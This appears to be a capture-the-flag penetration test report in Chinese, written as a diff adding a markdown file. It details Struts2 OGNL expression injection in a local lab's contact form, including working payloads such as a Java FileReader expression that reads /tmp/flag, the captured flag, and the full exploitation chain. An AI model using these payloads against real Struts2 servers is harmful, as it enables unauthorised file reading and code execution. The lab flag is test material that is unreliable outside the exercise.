@@ -1,0 +1,108 @@
+# Struts2 OGNL 表达式注入渗透测试报告
+
+## 1. 任务概述
+
+### 1.1 测试目标
+- 目标地址: http://127.0.0.1:32839/
+- 测试目的: 对目标 Web 应用进行渗透测试，获取 flag 字符串
+- 关键提示: 关注 /tmp 目录
+
+### 1.2 执行计划
+测试采用分阶段推进策略：
+1. Web 服务指纹识别与响应基线采集
+2. Struts2 OGNL 表达式注入漏洞验证
+3. 本地文件包含与路径遍历测试（后因 OGNL 利用成功而跳过）
+4. 命令注入验证（后因 OGNL 利用成功而跳过）
+5. 漏洞证据汇总与风险记录输出
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 Web 服务指纹与响应基线分析
+
+#### 2.1.1 根路径响应基线采集
+- 请求: GET http://127.0.0.1:32839/
+- 响应状态: HTTP/1.1 200
+- 响应体大小: 2049 字节
+- Content-Type: text/html; charset=ISO-8859-1
+- 页面标题: Customer service contact form
+- 表单结构: POST 表单，action 指向 `/sendMessageAction.action;jsessionid=C15840C0F8829EE385DDBC9612CA7135`
+- 输入字段: 唯一参数 `message` (textarea)
+- 会话机制: URL Rewriting + Cookie 双机制，Set-Cookie 下发 JSESSIONID
+
+#### 2.1.2 Action 端点响应与会话依赖分析
+- 带 jsessionid 请求: GET /sendMessageAction.action;jsessionid=911B1B324189744C9984FF5BE28C304B -> HTTP 200, 972 字节
+- 不带 jsessionid 请求: GET /sendMessageAction.action -> HTTP 200, 972 字节
+- 对比结论: 两者响应体完全一致，jsessionid 非访问必要条件
+- 可测试输入点: POST 参数 `message`
+
+### 2.2 Struts2 OGNL 表达式注入验证
+
+#### 2.2.1 基础 OGNL 表达式探测
+对 POST /sendMessageAction.action 的 message 参数进行三种语法测试：
+
+| Payload | 响应结果 | 判定 |
+|---------|----------|------|
+| `%{7*7}` | 原样回显 `%25%7B7*7%7D` | 未触发 |
+| `${7*7}` | 回显 `49` | 触发执行 |
+| `%{#context}` | 原样回显 `%25%7B%23context%7D` | 未触发 |
+
+结论: 仅 `${...}` 语法触发 OGNL 表达式执行，`%{...}` 语法无效。
+
+#### 2.2.2 /tmp 文件读取 OGNL 利用验证
+- Payload: `message=${new java.io.BufferedReader(new java.io.FileReader('/tmp/flag')).readLine()}`
+- 请求方式: POST /sendMessageAction.action
+- 响应状态: HTTP/1.1 200
+- 响应体关键内容: `<p>flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}</p>`
+- 结果: 成功读取 /tmp/flag 文件内容
+
+### 2.3 后续测试调整
+由于 OGNL 注入已成功获取 flag，以下测试被跳过以避免冗余操作：
+- 本地文件包含与路径遍历测试（子任务 1-3）
+- 命令注入与 /tmp 交互验证（子任务 1-4）
+
+### 2.4 漏洞证据汇总
+已通过 cybersecurity-risk 工具输出结构化高危风险记录：
+- 目标: http://127.0.0.1:32839/sendMessageAction.action
+- 类型: rce (OGNL 表达式注入)
+- 严重度: high
+- 完整请求/响应报文已落盘关联
+
+---
+
+## 3. 关键发现
+
+### 3.1 确认漏洞
+- 漏洞类型: Struts2 OGNL 表达式注入
+- 影响端点: POST /sendMessageAction.action
+- 注入参数: message
+- 有效语法: `${...}` (Dollar Sign 语法)
+- 无效语法: `%{...}` (Percent 语法)
+
+### 3.2 获取 Flag
+```
+flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}
+```
+
+### 3.3 完整利用链
+1. 通过爬虫发现 /sendMessageAction.action 端点及 message 参数
+2. 基线分析确认 jsessionid 非必要条件，聚焦 POST message 参数
+3. 使用 `${7*7}` 确认 OGNL 表达式执行，响应回显 49
+4. 构造文件读取 Payload: `${new java.io.BufferedReader(new java.io.FileReader('/tmp/flag')).readLine()}`
+5. 服务端执行 OGNL 表达式，读取 /tmp/flag 并在响应体 <p> 标签内回显 flag 内容
+
+---
+
+## 4. 证据文件索引
+
+| 阶段 | 请求文件 | 响应文件 |
+|------|----------|----------|
+| 根路径基线 | http-request-2753932702.txt | http-response-1554675218.txt |
+| OGNL 文件读取(Flag获取) | http-request-1656165094.txt | http-response-1152411450.txt |
+
+---
+
+## 5. 结论
+
+本次渗透测试成功达成目标。通过对 http://127.0.0.1:32839/ 的系统化测试，确认 /sendMessageAction.action 端点的 message 参数存在 Struts2 OGNL 表达式注入漏洞。攻击者可利用 `${...}` 语法在服务端执行任意 Java 表达式，实现任意文件读取。最终通过构造 java.io.FileReader 对象成功读取 /tmp/flag，获取 flag 值 `flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}`。完整利用链已验证可复现，相关请求/响应证据已归档。
